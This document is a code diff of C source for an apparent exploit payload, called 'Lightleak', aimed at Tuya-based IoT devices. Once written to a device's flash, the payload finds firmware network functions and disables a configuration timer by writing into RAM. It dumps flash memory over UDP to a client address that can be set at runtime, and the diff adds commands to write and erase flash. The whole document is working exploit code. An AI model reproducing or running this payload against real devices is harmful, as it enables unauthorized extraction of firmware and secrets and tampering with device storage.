@@ -2,8 +2,9 @@
  * Proper Payload for Lightleak Exploit
  *
  * This is the C source code for the "proper payload" that gets written
- * to the device's flash and executed. It can read flash memory and send
- * it back via UDP packets.
+ * to the device's flash and executed. It can:
+ * - Read flash memory and send it back via UDP (dump)
+ * - Write data to flash (flash)
  *
  * Build with ARM toolchain:
  * arm-none-eabi-gcc -mcpu=cortex-m0 -mthumb -Os -nostdlib -static \
@@ -27,18 +28,26 @@ static payload_intf_t intf = {0};
 typedef struct {
     int (*socket_create)(int type);  /* 0=TCP, 1=UDP */
     int (*sendto)(int fd, void *data, uint32_t len, void *addr, uint16_t port);
+    int (*recvfrom)(int fd, void *data, uint32_t len, void *addr, uint16_t *port);
     int (*close)(int fd);
 } net_intf_t;
 
 static net_intf_t net = {0};
 
+/* Client address for responses */
+static uint8_t client_addr[4] = {192, 168, 4, 2};
+static uint16_t client_port = 6670;
+
 /* Command codes */
 #define CMD_FLASH_READ   0x01
+#define CMD_FLASH_WRITE  0x02
 #define CMD_STOP_TIMER   0x0E
 #define CMD_FILL_INTF    0x10
+#define CMD_SET_CLIENT   0x11
 
 /* Response structure */
 #define RESPONSE_MAGIC   0x4C4C5253  /* "SRLL" */
+#define RESPONSE_ACK     0x4C4C4B41  /* "AKLL" */
 typedef struct __attribute__((packed)) {
     uint32_t magic;
     uint32_t offset;
@@ -65,7 +74,6 @@ static uint32_t find_func_by_string(const char *str, uint32_t start, uint32_t en
 
                 /* Check for LDR with PC-relative offset */
                 if ((instr & 0xFF00) == 0x4800) {
-                    uint8_t reg = instr & 0x07;
                     uint8_t word_offset = (instr >> 2) & 0x3F;
                     uint32_t load_addr = (ref & ~3) + 4 + word_offset * 4;
 
@@ -123,13 +131,11 @@ static int find_network_functions(void) {
     }
 
     /* Search within the function for socket creation call site */
-    /* movs r0, #1 followed by bl tuya_hal_net_socket_create */
     for (uint32_t addr = err_func; addr < err_func + 0x200; addr += 2) {
         uint16_t instr = *(uint16_t*)addr;
 
         /* movs r0, #1 */
         if (instr == 0x2001) {
-            /* Next should be BL */
             uint32_t bl_target = parse_bl(addr + 2);
             if (bl_target) {
                 net.socket_create = (void*)bl_target;
@@ -167,12 +173,33 @@ static int send_response(uint32_t offset, const uint8_t *data, uint16_t len, uin
     resp->seq = seq;
     memcpy(resp->data, data, len);
 
-    /* Send to the client IP and port */
-    /* Destination IP is stored by the caller */
-    /* Using broadcast for simplicity */
-    uint8_t dest_addr[4] = {192, 168, 4, 255};
-    net.sendto(fd, packet, sizeof(flash_response_t) + len, dest_addr, 6670);
+    /* Send to the client */
+    net.sendto(fd, packet, sizeof(flash_response_t) + len, client_addr, client_port);
 
+    net.close(fd);
+    return 0;
+}
+
+/**
+ * Send an acknowledgment packet.
+ */
+static int send_ack(uint32_t offset, uint16_t seq) {
+    if (net.socket_create == 0) {
+        return -1;
+    }
+
+    int fd = net.socket_create(1);
+    if (fd < 0) {
+        return -1;
+    }
+
+    uint8_t packet[12];
+    uint32_t *p = (uint32_t*)packet;
+    p[0] = RESPONSE_ACK;
+    p[1] = offset;
+    *(uint16_t*)(packet + 8) = seq;
+
+    net.sendto(fd, packet, 10, client_addr, client_port);
     net.close(fd);
     return 0;
 }
@@ -182,15 +209,14 @@ static int send_response(uint32_t offset, const uint8_t *data, uint16_t len, uin
  */
 static int cmd_flash_read(uint8_t *data, uint32_t offset, uint32_t length) {
     uint16_t seq = 0;
-    uint16_t chunk_size = 128;  /* Max payload per packet */
+    uint16_t chunk_size = 128;
 
     while (length > 0) {
         uint16_t read_len = (length > chunk_size) ? chunk_size : length;
 
         /* Read directly from flash (memory-mapped) */
         /* Need to account for CRC blocks in addressing */
-        uint32_t logical_offset = offset;
-        uint32_t physical_offset = (logical_offset / 32) * 34;
+        uint32_t physical_offset = (offset / 32) * 34;
 
         /* Send the chunk */
         send_response(
@@ -212,21 +238,42 @@ static int cmd_flash_read(uint8_t *data, uint32_t offset, uint32_t length) {
 }
 
 /**
+ * Write data to flash.
+ */
+static int cmd_flash_write(uint8_t *data, uint32_t offset, uint32_t length) {
+    if (intf.flash_write == 0) {
+        return -1;
+    }
+
+    /* Write data to flash */
+    intf.flash_write(data, offset, length);
+
+    return 0;
+}
+
+/**
+ * Erase flash sector.
+ */
+static int cmd_flash_erase(uint32_t offset) {
+    if (intf.flash_erase_sector == 0) {
+        return -1;
+    }
+
+    /* Erase the sector */
+    intf.flash_erase_sector(offset);
+
+    return 0;
+}
+
+/**
  * Stop the Tuya AP-config timeout timer.
  */
 static int cmd_stop_timer(void) {
     /* Search for timer structures and disable them */
-    /* This is device-specific and may need adjustment */
-
-    /* Common timer structures are at fixed offsets */
-    /* Timer disable register: write 0 to active flag */
-
-    /* Search for tuya_timer_handle or similar */
     for (uint32_t addr = 0x20000000; addr < 0x20010000; addr += 4) {
         uint32_t val = *(uint32_t*)addr;
         /* Look for timer callback patterns */
         if ((val & 0xFFFF0000) == 0x00010000) {
-            /* Possible timer structure, try to disable */
             *(uint32_t*)(addr + 8) = 0;  /* Clear timer active flag */
         }
     }
@@ -238,13 +285,21 @@ static int cmd_stop_timer(void) {
  * Fill the interface structure with bootloader functions.
  */
 static int cmd_fill_intf(uint8_t *data) {
-    /* Data contains function addresses from stager search */
     uint32_t *addrs = (uint32_t*)data;
 
     intf.flash_erase_sector = (void*)addrs[0];
     intf.flash_write = (void*)addrs[1];
-    intf.memcpy = (void*)0;  /* Use built-in */
+    intf.memcpy = (void*)0;
 
+    return 0;
+}
+
+/**
+ * Set client address for responses.
+ */
+static int cmd_set_client(uint8_t *data) {
+    memcpy(client_addr, data, 4);
+    client_port = *(uint16_t*)(data + 4);
     return 0;
 }
 
@@ -270,11 +325,20 @@ int main(uint8_t *data, void *intf_ptr, uint32_t command) {
             return cmd_flash_read(data + 8, offset, length);
         }
 
+        case CMD_FLASH_WRITE: {
+            uint32_t offset = *(uint32_t*)data;
+            uint32_t length = *(uint32_t*)(data + 4);
+            return cmd_flash_write(data + 8, offset, length);
+        }
+
         case CMD_STOP_TIMER:
             return cmd_stop_timer();
 
         case CMD_FILL_INTF:
             return cmd_fill_intf(data);
+
+        case CMD_SET_CLIENT:
+            return cmd_set_client(data);
 
         default:
             return -1;
